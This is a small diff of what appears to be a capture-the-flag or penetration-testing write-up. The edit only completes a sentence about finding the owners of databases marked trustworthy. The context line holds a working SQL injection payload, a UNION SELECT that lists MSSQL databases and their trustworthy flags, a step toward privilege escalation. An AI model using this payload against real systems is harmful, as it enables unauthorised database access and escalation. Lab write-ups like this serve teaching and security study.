@@ -275,7 +275,7 @@ This shows me i am `TRUSTWORTHY` on both `GearVaultShop` and `msdb`
 ' UNION SELECT '1',(SELECT name+':'+CAST(is_trustworthy_on AS VARCHAR(1))+',' FROM sys.databases FOR XML PATH('')),'3','4','5','6' -- -
 ```
 
-I now need to get thw 
+I now need to get the owners of these databases i am trustworthy on
 
 ![](Pasted%20image%2020261203191843.png)
 
